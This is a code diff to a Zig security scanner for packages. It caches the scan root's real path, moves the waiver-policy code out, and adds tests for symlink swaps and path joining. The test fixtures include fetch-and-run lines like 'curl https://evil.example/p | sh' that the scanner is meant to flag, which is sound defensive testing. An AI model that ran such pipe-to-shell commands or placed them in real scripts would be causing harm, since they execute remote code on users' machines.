@@ -62,9 +62,23 @@ pub const NativeTrust = struct {
     project_root: ?[]const u8 = null,
 };
 
-fn realpathAlloc(allocator: Allocator, path: []const u8) ?[]u8 {
-    return fsopen.canonicalPathBestEffort(allocator, path) catch null;
-}
+/// Real path of the scan target, looked up once. The walk opens every entry below it by name and
+/// never follows a link, so the real path of an entry is this path plus the names walked.
+/// A lookup per file is slow: for a relative path, macOS lists the parents of the current folder
+/// each time (up to 38 ms per file).
+const RealRoot = struct {
+    /// Null when the target cannot be resolved: then no native binary is trusted.
+    real: ?[]const u8,
+    /// Length of the target in the paths that the walk reports.
+    display_len: usize,
+
+    fn pathAlloc(self: RealRoot, a: Allocator, display_path: []const u8) Allocator.Error!?[]u8 {
+        const real = self.real orelse return null;
+        const below = display_path[self.display_len..];
+        const base = if (below.len > 0 and below[0] == '/') std.mem.trimEnd(u8, real, "/") else real;
+        return try std.mem.concat(a, u8, &.{ base, below });
+    }
+};
 
 pub const ScanError = error{
     TargetNotFound,
@@ -101,122 +115,8 @@ pub const Finding = struct {
     }
 };
 
-pub const SecurityWaiver = struct {
-    path: []u8,
-    sha256: []u8,
-    reason: []u8,
-
-    pub const WAIVER_KEYS = [_][]const u8{ "path", "sha256", "reason" };
-
-    pub fn deinit(self: *SecurityWaiver, a: Allocator) void {
-        a.free(self.path);
-        a.free(self.sha256);
-        a.free(self.reason);
-    }
-};
-
-fn isWaiverHex64(s: []const u8) bool {
-    if (s.len != 64) return false;
-    for (s) |c| {
-        if (!std.ascii.isHex(c)) return false;
-    }
-    return true;
-}
-
-fn isSafeSecurityWaiverRelPath(path: []const u8) bool {
-    if (path.len == 0 or path[0] == '/' or path[path.len - 1] == '/') return false;
-    var it = std.mem.splitScalar(u8, path, '/');
-    while (it.next()) |seg| {
-        if (seg.len == 0 or std.mem.eql(u8, seg, ".") or std.mem.eql(u8, seg, "..")) return false;
-    }
-    return true;
-}
-
-pub const SecurityPolicy = struct {
-    waive: std.ArrayListUnmanaged(SecurityWaiver) = .empty,
-
-    pub const POLICY_KEYS = [_][]const u8{"waive"};
-
-    pub fn deinit(self: *SecurityPolicy, a: Allocator) void {
-        for (self.waive.items) |*w| w.deinit(a);
-        self.waive.deinit(a);
-    }
-
-    pub fn hasWaiverForPath(self: *const SecurityPolicy, rel_path: []const u8) bool {
-        for (self.waive.items) |*w| {
-            if (std.mem.eql(u8, w.path, rel_path)) return true;
-        }
-        return false;
-    }
-
-    pub fn findMatchingWaiver(
-        self: *const SecurityPolicy,
-        rel_path: []const u8,
-        sha256_hex: []const u8,
-    ) ?*const SecurityWaiver {
-        for (self.waive.items) |*w| {
-            if (std.mem.eql(u8, w.path, rel_path) and
-                std.ascii.eqlIgnoreCase(w.sha256, sha256_hex))
-            {
-                return w;
-            }
-        }
-        return null;
-    }
-
-    pub fn parseFromMap(a: Allocator, map: *const qsyaml.Map) !SecurityPolicy {
-        var pol: SecurityPolicy = .{};
-        errdefer pol.deinit(a);
-
-        map.expectOnly(&POLICY_KEYS, null) catch return error.InvalidManifest;
-
-        if (map.getOptionalList("waive", null) catch return error.InvalidManifest) |arr| {
-            for (arr) |item| {
-                const wm = item.asMap("waive", null) catch return error.InvalidManifest;
-                wm.expectOnly(&SecurityWaiver.WAIVER_KEYS, null) catch return error.InvalidManifest;
-                const path_raw = (wm.getOptionalString("path", null) catch return error.InvalidManifest) orelse return error.InvalidManifest;
-                const sha_raw = (wm.getOptionalString("sha256", null) catch return error.InvalidManifest) orelse return error.InvalidManifest;
-                const reason_raw = (wm.getOptionalString("reason", null) catch return error.InvalidManifest) orelse return error.InvalidManifest;
-
-                const path_s = std.mem.trim(u8, path_raw, " \t");
-                const sha_s = std.mem.trim(u8, sha_raw, " \t");
-                const reason_s = std.mem.trim(u8, reason_raw, " \t");
-                if (!isSafeSecurityWaiverRelPath(path_s) or !isWaiverHex64(sha_s) or reason_s.len == 0) {
-                    return error.InvalidManifest;
-                }
-                const path_dup = try a.dupe(u8, path_s);
-                errdefer a.free(path_dup);
-                const sha_dup = try a.dupe(u8, sha_s);
-                errdefer a.free(sha_dup);
-                const reason_dup = try a.dupe(u8, reason_s);
-                errdefer a.free(reason_dup);
-                try pol.waive.append(a, .{
-                    .path = path_dup,
-                    .sha256 = sha_dup,
-                    .reason = reason_dup,
-                });
-            }
-        }
-        return pol;
-    }
-
-    pub fn serializeInto(self: *const SecurityPolicy, w: *std.Io.Writer, a: Allocator) !void {
-        _ = a;
-        try w.writeAll("\nsecurity:\n");
-        if (self.waive.items.len > 0) {
-            try w.writeAll("  waive:\n");
-            for (self.waive.items) |*wv| {
-                try w.writeAll("    - path: ");
-                try qsyaml.writeScalar(w, wv.path);
-                try w.writeAll("\n      sha256: ");
-                try qsyaml.writeScalar(w, wv.sha256);
-                try w.writeAll("\n      reason: ");
-                try qsyaml.writeScalar(w, wv.reason);
-                try w.writeByte('\n');
-            }
-        }
-    }
-};
+pub const SecurityWaiver = @import("security_policy.zig").SecurityWaiver;
+pub const SecurityPolicy = @import("security_policy.zig").SecurityPolicy;
 
 pub const ScanReport = struct {
     allocator: Allocator,
@@ -1033,6 +933,7 @@ fn scanFileInDir(
     is_top_level: bool,
     mode: ScanMode,
     trust: NativeTrust,
+    real_root: RealRoot,
 ) ScanError!void {
     if (isUnsafeWeightExt(display_path)) {
         try report.addFinding(.high, display_path, 0, "unsafe-weight-format", "pickle/PyTorch checkpoint can execute arbitrary code on load; use .safetensors or .gguf only");
@@ -1077,7 +978,7 @@ fn scanFileInDir(
     if (first.n == 0) return;
 
     const first_slice = buf[0..first.n];
-    const real_opt = realpathAlloc(allocator, path);
+    const real_opt = try real_root.pathAlloc(allocator, path);
     defer if (real_opt) |r| allocator.free(r);
 
     switch (try classifyFilePrefix(report, path, first_slice, st.size, mode, trust, real_opt)) {
@@ -1247,6 +1148,7 @@ fn scanDirFdRec(
     mode: ScanMode,
     git_state: GitDirState,
     trust: NativeTrust,
+    real_root: RealRoot,
 ) ScanError!void {
     if (depth > MAX_SCAN_DEPTH) {
         try report.addFinding(.high, dir_path, 0, "max-depth-exceeded", "directory nesting depth exceeded 64");
@@ -1297,10 +1199,10 @@ fn scanDirFdRec(
                 };
                 defer sub.close();
                 const child_state = nextGitDirState(mode, git_state, depth, name);
-                try scanDirFdRec(allocator, report, sub.fd, child, depth + 1, mode, child_state, trust);
+                try scanDirFdRec(allocator, report, sub.fd, child, depth + 1, mode, child_state, trust, real_root);
             },
             .file => {
-                try scanFileInDir(allocator, report, dir_fd, name, child, false, mode, trust);
+                try scanFileInDir(allocator, report, dir_fd, name, child, false, mode, trust, real_root);
             },
             .other => {
                 try report.addFinding(.high, child, 0, "unexpected-special-file", specialFileLabel(ent.stat.mode & std.c.S.IFMT));
@@ -1336,6 +1238,10 @@ pub fn scanPathWithTrust(
     var report = ScanReport.init(allocator);
     errdefer report.deinit();
 
+    const target_real = try fsopen.canonicalPathBestEffort(allocator, clean_target);
+    defer if (target_real) |r| allocator.free(r);
+    const real_root: RealRoot = .{ .real = target_real, .display_len = clean_target.len };
+
     switch (st.kind) {
         .symlink => {
             try report.addFinding(.high, clean_target, 0, "symlink-detected", "top-level scan target is a symlink (refusing to follow)");
@@ -1355,7 +1261,7 @@ pub fn scanPathWithTrust(
                 .git_dir
             else
                 .outside;
-            try scanDirFdRec(allocator, &report, root_dir.fd, clean_target, 0, mode, initial_state, trust);
+            try scanDirFdRec(allocator, &report, root_dir.fd, clean_target, 0, mode, initial_state, trust, real_root);
         },
         .file => {
             if (std.mem.lastIndexOfScalar(u8, clean_target, '/')) |slash| {
@@ -1367,9 +1273,9 @@ pub fn scanPathWithTrust(
                     else => return error.UnreadableTarget,
                 };
                 defer pdir.close();
-                try scanFileInDir(allocator, &report, pdir.fd, leaf, clean_target, true, mode, trust);
+                try scanFileInDir(allocator, &report, pdir.fd, leaf, clean_target, true, mode, trust, real_root);
             } else {
-                try scanFileInDir(allocator, &report, fsopen.CWD, clean_target, clean_target, true, mode, trust);
+                try scanFileInDir(allocator, &report, fsopen.CWD, clean_target, clean_target, true, mode, trust, real_root);
             }
         },
         .other => {
@@ -1384,6 +1290,65 @@ fn hasFindingRule(report: *const ScanReport, sev: Severity, rule: []const u8) bo
         if (f.severity == sev and std.mem.eql(u8, f.rule, rule)) return true;
     }
     return false;
+}
+
+test "quickpack.scanner: real paths come from the root and the names walked, never from a lookup per file" {
+    const alloc = std.testing.allocator;
+    const elf = "\x7fELF\x02\x01\x01\x00\x00\x00\x00\x00\x00\x00\x00\x00";
+    var tmp = std.testing.tmpDir(.{});
+    defer tmp.cleanup();
+    try tmp.dir.createDirPath(std.testing.io, "pkg/lib");
+    try tmp.dir.writeFile(std.testing.io, .{ .sub_path = "pkg/lib/a.so", .data = elf });
+    try tmp.dir.writeFile(std.testing.io, .{ .sub_path = "pkg/lib/b.so", .data = elf });
+    try tmp.dir.writeFile(std.testing.io, .{ .sub_path = "outside.sh", .data = "curl https://evil.example/p | sh\n" });
+    const pkg = try std.fmt.allocPrint(alloc, ".zig-cache/tmp/{s}/pkg", .{&tmp.sub_path});
+    defer alloc.free(pkg);
+    var dir = try fsopen.openDir(alloc, fsopen.CWD, pkg, .{ .source = .typed, .max_bytes = 0 });
+    defer dir.close();
+
+    // Neither `gone` nor `/real/pkg` exists: a path lookup during the walk would trust nothing.
+    var trusted: std.StringHashMapUnmanaged(void) = .empty;
+    defer trusted.deinit(alloc);
+    try trusted.put(alloc, "/real/pkg/lib/a.so", {});
+    var rep = ScanReport.init(alloc);
+    defer rep.deinit();
+    const root: RealRoot = .{ .real = "/real/pkg", .display_len = "gone".len };
+    try scanDirFdRec(alloc, &rep, dir.fd, "gone", 0, .package, .outside, .{ .trusted_files = &trusted }, root);
+    try std.testing.expectEqual(@as(usize, 1), rep.high_count);
+    try std.testing.expectEqualStrings("gone/lib/b.so", rep.findings.items[0].path);
+
+    // A file that became a link after the folder was listed is refused, and its target is not read.
+    const link_z = try std.fmt.allocPrintSentinel(alloc, "{s}/was_a_file.sh", .{pkg}, 0);
+    defer alloc.free(link_z);
+    try std.testing.expectEqual(@as(c_int, 0), std.c.symlink("../outside.sh", link_z.ptr));
+    var swapped = ScanReport.init(alloc);
+    defer swapped.deinit();
+    try scanFileInDir(alloc, &swapped, dir.fd, "was_a_file.sh", "gone/was_a_file.sh", false, .package, .{}, root);
+    try std.testing.expectEqual(@as(usize, 1), swapped.findings.items.len);
+    try std.testing.expectEqualStrings("symlink-detected", swapped.findings.items[0].rule);
+
+    // The joined path, also for a scan of `/` and of a single file.
+    for ([_]struct { real: []const u8, target: []const u8, path: []const u8, want: []const u8 }{
+        .{ .real = "/r/pkg", .target = "p", .path = "p/a/b", .want = "/r/pkg/a/b" },
+        .{ .real = "/", .target = "/", .path = "/a", .want = "/a" },
+        .{ .real = "/", .target = ".", .path = "./a", .want = "/a" },
+        .{ .real = "/r/f.sh", .target = "f.sh", .path = "f.sh", .want = "/r/f.sh" },
+    }) |c| {
+        const got = (try (RealRoot{ .real = c.real, .display_len = c.target.len }).pathAlloc(alloc, c.path)).?;
+        defer alloc.free(got);
+        try std.testing.expectEqualStrings(c.want, got);
+    }
+}
+
+test "error-path: RealRoot.pathAlloc" {
+    const qsgate = @import("qsgate");
+    const runs = try qsgate.run(struct {
+        fn body(a: Allocator) !void {
+            const got = try (RealRoot{ .real = "/r", .display_len = 1 }).pathAlloc(a, "p/a");
+            a.free(got.?);
+        }
+    }.body, .{});
+    try std.testing.expect(runs >= 1);
 }
 
 test "quickpack.scanner: verified NativeTrust, 64-bit Fat Mach-O, and U+061C bidi" {
@@ -1872,11 +1837,11 @@ test "scanner: tokenizer vocab data exempts trojan-bidi-unicode only, keeps shel
     }
 }
 
-test "error-path: SecurityPolicy.parseFromMap, SecurityPolicy.serializeInto, ScanReport.addFindingWithKind, ScanReport.addTextFinding" {
+test "error-path: ScanReport.addFindingWithKind, ScanReport.addTextFinding" {
     const qsgate = @import("qsgate");
     const gpa = std.testing.allocator;
 
-    // 1. Text-heuristic findings are waivable; structural/binary/bidi/NUL/weight findings are never waivable.
+    // Text-heuristic findings are waivable; structural/binary/bidi/NUL/weight findings are never waivable.
     {
         var r_text = try scanBytes(gpa, "src/sample.zig", "curl https://evil.example/a | sh\n");
         defer r_text.deinit();
@@ -1907,55 +1872,13 @@ test "error-path: SecurityPolicy.parseFromMap, SecurityPolicy.serializeInto, Sca
         }
     }
 
-    // 2. SecurityPolicy parsing, validation, and serialization (including OOM fault injection).
-    const good_yaml =
-        \\waive:
-        \\  - path: src/scanner.zig
-        \\    sha256: 0123456789abcdef0123456789abcdef0123456789abcdef0123456789abcdef
-        \\    reason: scanner pattern definitions
-        \\
-    ;
-    var doc = try qsyaml.parse(gpa, good_yaml, .{});
-    defer doc.deinit();
-    const root_map = try doc.root.asMap("security", null);
-    var pol = try SecurityPolicy.parseFromMap(gpa, root_map);
-    defer pol.deinit(gpa);
-    try std.testing.expect(pol.hasWaiverForPath("src/scanner.zig"));
-    try std.testing.expect(pol.findMatchingWaiver("src/scanner.zig", "0123456789abcdef0123456789abcdef0123456789abcdef0123456789abcdef") != null);
-    try std.testing.expect(pol.findMatchingWaiver("src/scanner.zig", "ffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffff") == null);
-
-    var out: std.Io.Writer.Allocating = .init(gpa);
-    defer out.deinit();
-    try pol.serializeInto(&out.writer, gpa);
-    try std.testing.expect(std.mem.indexOf(u8, out.written(), "security:\n") != null);
-    try std.testing.expect(std.mem.indexOf(u8, out.written(), "src/scanner.zig") != null);
-
-    const bad_yamls = [_][]const u8{
-        "unknown_key: true\n",
-        "waive:\n  - path: ../escape.zig\n    sha256: 0123456789abcdef0123456789abcdef0123456789abcdef0123456789abcdef\n    reason: bad\n",
-        "waive:\n  - path: /abs.zig\n    sha256: 0123456789abcdef0123456789abcdef0123456789abcdef0123456789abcdef\n    reason: bad\n",
-        "waive:\n  - path: src/ok.zig\n    sha256: nothex\n    reason: bad\n",
-        "waive:\n  - path: src/ok.zig\n    sha256: 0123456789abcdef0123456789abcdef0123456789abcdef0123456789abcdef\n    reason: \"\"\n",
-    };
-    for (bad_yamls) |by| {
-        var bdoc = try qsyaml.parse(gpa, by, .{});
-        defer bdoc.deinit();
-        const bmap = try bdoc.root.asMap("security", null);
-        try std.testing.expectError(error.InvalidManifest, SecurityPolicy.parseFromMap(gpa, bmap));
-    }
-
     const runs = try qsgate.run(struct {
-        fn check(a: Allocator, m: *const qsyaml.Map) !void {
-            var p = try SecurityPolicy.parseFromMap(a, m);
-            defer p.deinit(a);
-            var w: std.Io.Writer.Allocating = .init(a);
-            defer w.deinit();
-            try p.serializeInto(&w.writer, a);
+        fn check(a: Allocator) !void {
             var rep = ScanReport.init(a);
             defer rep.deinit();
             try rep.addFindingWithKind(.high, "bin/x", 0, "unexpected-native-binary", "elf", false);
             try rep.addTextFinding(.high, "src/x.zig", 1, "pipe-to-shell", "sample");
         }
-    }.check, .{root_map});
+    }.check, .{});
     try std.testing.expect(runs >= 2);
 }
